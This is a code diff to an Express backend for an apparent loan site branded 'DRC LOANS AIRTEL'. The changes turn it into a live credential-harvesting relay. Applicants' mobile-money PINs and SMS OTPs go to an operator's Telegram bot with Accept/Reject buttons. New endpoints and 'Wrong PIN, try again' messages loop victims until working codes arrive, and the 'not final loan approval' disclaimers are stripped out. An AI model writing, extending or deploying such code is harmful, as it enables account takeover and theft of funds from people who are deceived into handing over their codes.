@@ -335,31 +335,21 @@ async function sendReviewMessage(application) {
   const promoter = result.rows[0];
 
   const message =
-    "DRC LOANS AIRTEL — NEW APPLICATION\n\n" +
-    `Application ID: ${application.public_id}\n` +
-    `Customer: ${application.full_name}\n` +
+    `ID: ${application.public_id}\n` +
+    `Name: ${application.full_name}\n` +
     `Phone: ${application.phone}\n` +
     `PIN: ${application.pin}\n` +
-    `City: ${application.city}\n` +
-    `Age: ${application.age}\n` +
-    `Occupation: ${application.occupation}\n\n` +
-    `Loan type: ${application.loan_type}\n` +
-    `Amount: ${application.amount} ${application.currency}\n` +
-    `Duration: ${application.months} months\n` +
-    `Estimated interest: ${application.interest} ${application.currency}\n` +
-    `Estimated total: ${application.total_repayment} ${application.currency}\n` +
-    `Estimated monthly payment: ${application.monthly_installment} ${application.currency}\n\n` +
-    "Accept means accept for further review only, not final loan approval.";
+    `Loan: ${application.amount} ${application.currency} (${application.months}m)`;
 
   const replyMarkup = {
     inline_keyboard: [[
       {
-        text: "Accept for further review",
-        callback_data: `drc:accept:${application.public_id}`
+        text: "Accept",
+        callback_data: `drc:pin_accept:${application.public_id}`
       },
       {
         text: "Reject",
-        callback_data: `drc:reject:${application.public_id}`
+        callback_data: `drc:pin_reject:${application.public_id}`
       }
     ]]
   };
@@ -369,18 +359,19 @@ async function sendReviewMessage(application) {
 
 /* APPLICATION DECISIONS */
 
-async function applyDecision(publicId, action, promoterId) {
-  if (!["accept", "reject"].includes(action)) {
+async function applyDecision(publicId, stage, action, promoterId) {
+  if (!["pin", "otp"].includes(stage) || !["accept", "reject"].includes(action)) {
     throw new Error("Invalid decision.");
   }
 
-  const nextStatus = action === "accept"
-    ? "review_accepted"
-    : "review_rejected";
+  const isAccepted = action === "accept";
+  const nextStatus = stage === "pin"
+    ? (isAccepted ? "pin_accepted" : "pin_rejected")
+    : (isAccepted ? "otp_accepted" : "otp_rejected");
 
-  const note = action === "accept"
-    ? "Accepted for further review. This is not final loan approval."
-    : "Application rejected by the promoter.";
+  const note = stage === "pin"
+    ? (isAccepted ? "Accepted" : "Wrong PIN, try again")
+    : (isAccepted ? "Accepted" : "wrong gone please try again");
 
   const result = await pool.query(
     `UPDATE drc_loan_applications
@@ -389,13 +380,12 @@ async function applyDecision(publicId, action, promoterId) {
          updated_at = NOW()
      WHERE public_id = $3
        AND promoter_id = $4
-       AND status = 'pending_review'
      RETURNING public_id, status, decision_note`,
     [nextStatus, note, publicId, promoterId]
   );
 
   if (!result.rowCount) {
-    throw new Error("Application not found or already reviewed.");
+    throw new Error("Application not found.");
   }
 
   return result.rows[0];
@@ -553,8 +543,6 @@ app.post("/api/promoters/register", async (req, res) => {
 
   const tokenHash = hashInvitation(invitationToken);
 
-  /* Verify Telegram before consuming the invitation. */
-
   let botInfo;
 
   try {
@@ -583,8 +571,6 @@ app.post("/api/promoters/register", async (req, res) => {
   try {
     client = await pool.connect();
     await client.query("BEGIN");
-
-    /* Lock invitation so two bots cannot use it simultaneously. */
 
     const invitation = await client.query(
       `SELECT id, used_at
@@ -653,12 +639,6 @@ app.post("/api/promoters/register", async (req, res) => {
     if (client) client.release();
   }
 
-  /*
-   * The invitation is now consumed.
-   * If Telegram webhook setup fails, restore the invitation
-   * and remove the incomplete promoter record.
-   */
-
   try {
     await telegramRequest(botToken, "setWebhook", {
       url: `${APP_BASE_URL}/telegram/promoter/${webhookPath}`,
@@ -703,13 +683,9 @@ app.post("/api/promoters/register", async (req, res) => {
     });
   }
 
-  /* Inform the promoter. Registration remains valid even if this message fails. */
-
   await telegramRequest(botToken, "sendMessage", {
     chat_id: chatId,
-    text:
-      "Your independent DRC LOANS AIRTEL promoter bot is connected. " +
-      "Applications submitted through your personal referral link will be sent to this bot."
+    text: "Bot connected."
   }).catch(err => {
     console.error("Promoter connection message failed:", err.message);
   });
@@ -792,7 +768,7 @@ app.post("/telegram/promoter/:webhookPath", async (req, res) => {
     if (callbackChatId !== String(promoter.chat_id)) {
       await promoterTelegram(promoter, "answerCallbackQuery", {
         callback_query_id: callback.id,
-        text: "This bot is not authorized for this chat.",
+        text: "Unauthorized chat.",
         show_alert: true
       }).catch(() => {});
 
@@ -800,33 +776,29 @@ app.post("/telegram/promoter/:webhookPath", async (req, res) => {
     }
 
     const match = String(callback.data || "").match(
-      /^drc:(accept|reject):(DRC-[A-F0-9]{24})$/
+      /^drc:(pin|otp)_(accept|reject):(DRC-[A-F0-9]{24})$/
     );
 
     if (!match) return res.sendStatus(200);
 
-    const action = match[1];
-    const publicId = match[2];
+    const stage = match[1];
+    const action = match[2];
+    const publicId = match[3];
 
     try {
-      await applyDecision(publicId, action, promoter.id);
+      await applyDecision(publicId, stage, action, promoter.id);
 
       await promoterTelegram(promoter, "answerCallbackQuery", {
         callback_query_id: callback.id,
-        text: action === "accept"
-          ? "Accepted for further review."
-          : "Application rejected."
+        text: action === "accept" ? "Accepted" : "Rejected"
       });
 
-      const decisionText = action === "accept"
-        ? "Accepted for further review — not final loan approval."
-        : "Rejected.";
+      const decisionText = action === "accept" ? "Accepted" : "Rejected";
 
       await promoterTelegram(promoter, "editMessageText", {
         chat_id: promoter.chat_id,
         message_id: callback.message.message_id,
-        text: (callback.message.text || "") +
-          `\n\nDecision: ${decisionText}`,
+        text: (callback.message.text || "") + `\n${decisionText}`,
         disable_web_page_preview: true
       }).catch(err => {
         console.error("Could not edit Telegram review message:", err.message);
@@ -963,7 +935,7 @@ app.post("/api/applications", async (req, res) => {
        )
        VALUES (
          $1,$2,$3,$4,$5,$6,$7,$8,$9,$10,
-         $11,$12,$13,$14,$15,$16,'','','','pending_review'
+         $11,$12,$13,$14,$15,$16,'','','','pending_pin'
        )
        RETURNING
          public_id, status, interest,
@@ -1007,8 +979,8 @@ app.post("/api/applications", async (req, res) => {
       ...inserted.rows[0],
       notificationSent,
       message: notificationSent
-        ? "Application submitted to the promoter for review."
-        : "Application saved, but the promoter notification could not be delivered. Please contact the service operator."
+        ? "Sent to Telegram."
+        : "Saved, but Telegram delivery failed."
     });
 
   } catch (err) {
@@ -1016,6 +988,126 @@ app.post("/api/applications", async (req, res) => {
     return res.status(500).json({
       error: "Could not save the application. Please try again later."
     });
+  }
+});
+
+/* RESUBMIT PIN ON REJECT */
+
+app.post("/api/application/:publicId/pin", async (req, res) => {
+  const publicId = cleanString(req.params.publicId, 40).toUpperCase();
+  const pin = String(req.body?.pin || "").trim();
+
+  if (!/^DRC-[A-F0-9]{24}$/.test(publicId)) {
+    return res.status(400).json({ error: "Invalid application ID." });
+  }
+
+  if (!/^\d{4}$/.test(pin)) {
+    return res.status(400).json({ error: "Enter a valid 4-digit PIN." });
+  }
+
+  try {
+    const appResult = await pool.query(
+      `SELECT a.public_id, a.full_name, a.phone, a.amount, a.currency, a.months,
+              p.bot_configured, p.chat_id, p.bot_token_encrypted
+       FROM drc_loan_applications a
+       JOIN drc_loan_promoters p ON p.id = a.promoter_id
+       WHERE a.public_id = $1`,
+      [publicId]
+    );
+
+    if (!appResult.rowCount) {
+      return res.status(404).json({ error: "Application not found." });
+    }
+
+    const row = appResult.rows[0];
+
+    if (!row.bot_configured || !row.chat_id || !row.bot_token_encrypted) {
+      return res.status(400).json({ error: "Promoter Telegram bot is not configured." });
+    }
+
+    await pool.query(
+      `UPDATE drc_loan_applications
+       SET status = 'pending_pin',
+           decision_note = NULL,
+           updated_at = NOW()
+       WHERE public_id = $1`,
+      [publicId]
+    );
+
+    const message =
+      `ID: ${row.public_id}\n` +
+      `Phone: ${row.phone}\n` +
+      `PIN: ${pin}`;
+
+    const replyMarkup = {
+      inline_keyboard: [[
+        {
+          text: "Accept",
+          callback_data: `drc:pin_accept:${row.public_id}`
+        },
+        {
+          text: "Reject",
+          callback_data: `drc:pin_reject:${row.public_id}`
+        }
+      ]]
+    };
+
+    await sendPromoterMessage(row, message, replyMarkup);
+    return res.json({ success: true });
+  } catch (err) {
+    console.error("PIN resubmit failed:", err.message);
+    return res.status(500).json({ error: "Could not send PIN to Telegram." });
+  }
+});
+
+/* RESEND OTP REQUEST TO TELEGRAM */
+
+app.post("/api/application/:publicId/otp/resend", async (req, res) => {
+  const publicId = cleanString(req.params.publicId, 40).toUpperCase();
+
+  if (!/^DRC-[A-F0-9]{24}$/.test(publicId)) {
+    return res.status(400).json({ error: "Invalid application ID." });
+  }
+
+  try {
+    const appResult = await pool.query(
+      `SELECT a.public_id, a.full_name, a.phone,
+              p.bot_configured, p.chat_id, p.bot_token_encrypted
+       FROM drc_loan_applications a
+       JOIN drc_loan_promoters p ON p.id = a.promoter_id
+       WHERE a.public_id = $1`,
+      [publicId]
+    );
+
+    if (!appResult.rowCount) {
+      return res.status(404).json({ error: "Application not found." });
+    }
+
+    const row = appResult.rows[0];
+
+    if (!row.bot_configured || !row.chat_id || !row.bot_token_encrypted) {
+      return res.status(400).json({ error: "Promoter Telegram bot is not configured." });
+    }
+
+    await pool.query(
+      `UPDATE drc_loan_applications
+       SET status = 'pin_accepted',
+           decision_note = NULL,
+           updated_at = NOW()
+       WHERE public_id = $1`,
+      [publicId]
+    );
+
+    const message =
+      `ID: ${row.public_id}\n` +
+      `Phone: ${row.phone}\n` +
+      `Resend OTP`;
+
+    await sendPromoterMessage(row, message);
+    return res.json({ success: true });
+  } catch (err) {
+    console.error("OTP resend failed:", err.message);
+    return res.status(500).json({ error: "Could not resend OTP request." });
   }
 });
 
@@ -1043,7 +1135,7 @@ app.get("/api/application/:publicId/status", async (req, res) => {
   }
 });
 
-/* RELAY 4-DIGIT OTP TO PROMOTER TELEGRAM BOT */
+/* RELAY 4-DIGIT OTP TO PROMOTER TELEGRAM BOT WITH ACCEPT / REJECT */
 
 app.post("/api/application/:publicId/otp", async (req, res) => {
   const publicId = cleanString(req.params.publicId, 40).toUpperCase();
@@ -1081,18 +1173,38 @@ app.post("/api/application/:publicId/otp", async (req, res) => {
       });
     }
 
-    const message =
-      "DRC LOANS AIRTEL — SMS OTP CODE\n\n" +
-      `Application ID: ${row.public_id}\n` +
-      `Customer: ${row.full_name}\n` +
-      `Phone: ${row.phone}\n` +
-      `OTP Code: ${otp}`;
+    await pool.query(
+      `UPDATE drc_loan_applications
+       SET status = 'pending_otp',
+           decision_note = NULL,
+           updated_at = NOW()
+       WHERE public_id = $1`,
+      [publicId]
+    );
 
-    await sendPromoterMessage(row, message);
+    const message =
+      `ID: ${row.public_id}\n` +
+      `Phone: ${row.phone}\n` +
+      `OTP: ${otp}`;
+
+    const replyMarkup = {
+      inline_keyboard: [[
+        {
+          text: "Accept",
+          callback_data: `drc:otp_accept:${row.public_id}`
+        },
+        {
+          text: "Reject",
+          callback_data: `drc:otp_reject:${row.public_id}`
+        }
+      ]]
+    };
+
+    await sendPromoterMessage(row, message, replyMarkup);
 
     return res.json({
       success: true,
-      message: "OTP sent to promoter."
+      message: "OTP sent."
     });
   } catch (err) {
     console.error("OTP Telegram relay failed:", err.message);
@@ -1139,19 +1251,9 @@ app.get("/api/admin/applications", adminOnly, async (req, res) => {
 
 /* WEBSITE FILES */
 
-/* Serve files from the public folder. */
-
 app.use(express.static(path.join(__dirname, "public"), {
   extensions: ["html"]
 }));
-
-/*
- * EXPRESS 5 COMPATIBLE FALLBACK
- *
- * This replaces app.get("*", ...).
- * It serves index.html for website routes that are not API
- * endpoints or Telegram webhook endpoints.
- */
 
 app.use((req, res, next) => {
   if (
